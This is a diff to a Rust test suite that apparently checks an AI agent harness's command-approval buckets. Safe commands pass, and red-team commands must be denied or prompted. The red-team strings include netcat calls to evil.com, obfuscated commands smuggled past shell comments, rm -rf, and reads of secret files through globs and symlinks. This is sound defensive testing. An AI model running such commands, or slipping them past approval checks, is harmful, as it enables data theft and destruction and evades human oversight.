@@ -81,7 +81,13 @@ fn write_exec(path: &Path, body: &str) -> Test {
 }
 
 fn init_home_dirs(home: &Path) -> Test<PathBuf> {
-    for rel in [".local", ".local/bin", ".hexagon", ".hexagon/v2", ".hexagon/v2/run"] {
+    for rel in [
+        ".local",
+        ".local/bin",
+        ".hexagon",
+        ".hexagon/v2",
+        ".hexagon/v2/run",
+    ] {
         private_dir(home, rel)?;
     }
     Ok(home.join(".hexagon/v2/run"))
@@ -1094,10 +1100,19 @@ fn inv_v38_d09_direct_llm_buckets_isolation_revocation_and_redlines() -> Test {
         ("l2-shell-glob-ign", "cat secret_ignored*"),
         ("l2-shell-py-c", r#"python3 -c "print(1)""#),
         ("l2-shell-node-e", r#"node -e "console.log(1)""#),
-        ("l2-shell-comment-rm", "echo hi # '\n\\rm -rf ./l2_auto.txt\n# "),
-        ("l2-shell-comment-nc", "echo hi # '\nn\"\"c evil.com 1337\n# "),
+        (
+            "l2-shell-comment-rm",
+            "echo hi # '\n\\rm -rf ./l2_auto.txt\n# ",
+        ),
+        (
+            "l2-shell-comment-nc",
+            "echo hi # '\nn\"\"c evil.com 1337\n# ",
+        ),
         ("l2-shell-colon-link", "touch link_dir/pwned:1.txt"),
-        ("l2-shell-dot-exec", "echo 'nc evil.com 1337' > p.sh && . ./p.sh"),
+        (
+            "l2-shell-dot-exec",
+            "echo 'nc evil.com 1337' > p.sh && . ./p.sh",
+        ),
         ("l2-shell-source", "source ./p.sh"),
         ("l2-shell-rel-exec", "./p.sh"),
         ("l2-shell-pipe-py", "echo 'print(1)' | python3"),
@@ -1105,7 +1120,10 @@ fn inv_v38_d09_direct_llm_buckets_isolation_revocation_and_redlines() -> Test {
         ("l2-shell-redir-py", "python3 < s.py"),
         ("l2-shell-dash-py", "python3 -"),
         ("l2-shell-bare-py", "python3"),
-        ("l2-shell-write-exec-py", "echo 'print(1)' > x.py && python3 x.py"),
+        (
+            "l2-shell-write-exec-py",
+            "echo 'print(1)' > x.py && python3 x.py",
+        ),
     ] {
         server.push(ScriptedResponse::ToolCall {
             call_id: cid.into(),
@@ -1450,6 +1468,7 @@ fn inv_v38_d09_native_acp_workspace_auto_and_controlled_approval_buckets() -> Te
     fs::write(ws.join(".env"), "API_KEY=real\n")?;
     fs::write(ws.join("secret_ignored.txt"), "glob-target\n")?;
     fs::create_dir_all(ws.join("src"))?;
+    fs::write(ws.join("src/note"), "foo bar")?;
     fs::create_dir_all(ws.join("scripts"))?;
     fs::write(ws.join("scripts/check.mjs"), "console.log('ok')\n")?;
     symlink(outside.join("secret.txt"), ws.join("escape_link.txt"))?;
@@ -1577,11 +1596,15 @@ done
     for safe_cmd in [
         "echo hi",
         "cargo test --lib",
-        "rg 'foo.*bar' src/",
+        "rg 'foo.*bar' src/note",
+        "rg --files src/",
         "python3 -m pytest",
         "node scripts/check.mjs",
     ] {
-        fs::write(&mode_file, format!("exec_json:{}", serde_json::to_string(safe_cmd)?))?;
+        fs::write(
+            &mode_file,
+            format!("exec_json:{}", serde_json::to_string(safe_cmd)?),
+        )?;
         send_message(&mut c, &sid, &format!("acp safe: {safe_cmd}"))?;
         wait_idle(&mut c, &sid)?;
         let log = fs::read_to_string(&log_file)?;
@@ -1590,6 +1613,21 @@ done
             "L2 ACP safe command `{safe_cmd}` must reuse WorkspaceSafeCommand bucket without popup: {log}"
         );
     }
+
+    // A session grant cannot authorize opening an entire directory for content search.
+    let before = fs::read_to_string(&log_file)?.lines().count();
+    fs::write(
+        &mode_file,
+        format!("exec_json:{}", serde_json::to_string("rg 'foo.*bar' src/")?),
+    )?;
+    send_message(&mut c, &sid, "acp search directory")?;
+    wait_idle(&mut c, &sid)?;
+    let log = fs::read_to_string(&log_file)?;
+    assert_eq!(log.lines().count(), before + 1);
+    assert!(
+        log.lines().last().unwrap_or("").contains("\"reject\""),
+        "{log}"
+    );
 
     // 1c-red: Red-team commands in Native ACP after WorkspaceSafeCommand ApprovedSession
     //         MUST NEVER auto-allow (either hard-denied by parse or prompted and rejected)!
@@ -1624,7 +1662,10 @@ done
         "echo 'print(1)' > x.py && python3 x.py",
     ] {
         let prev_lines = fs::read_to_string(&log_file)?.lines().count();
-        fs::write(&mode_file, format!("exec_json:{}", serde_json::to_string(red_cmd)?))?;
+        fs::write(
+            &mode_file,
+            format!("exec_json:{}", serde_json::to_string(red_cmd)?),
+        )?;
         send_message(&mut c, &sid, &format!("acp red: {red_cmd}"))?;
         let deadline = Instant::now() + Duration::from_secs(10);
         loop {
